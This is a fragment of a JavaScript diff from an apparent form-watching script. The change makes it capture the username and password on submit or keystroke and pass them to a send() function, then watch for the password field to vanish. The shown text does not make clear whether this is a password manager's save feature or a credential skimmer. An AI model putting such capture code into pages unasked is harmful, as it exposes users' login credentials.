@@ -67,7 +67,12 @@
       else if (!passwords(inputs(document)).length) { clearInterval(timer); report(); }
     }, 500);
   };
-  const attempt = (scope) => { remember(scope); if (sent) watch(); };
+  const attempt = (scope) => {
+    remember(scope);
+    if (!sent) return;
+    send({ tried: { username: sent.username, password: sent.password } });
+    watch();
+  };
   addEventListener('submit', (e) => attempt(target(e)), true);
   addEventListener('keydown', (e) => {
     const el = target(e);
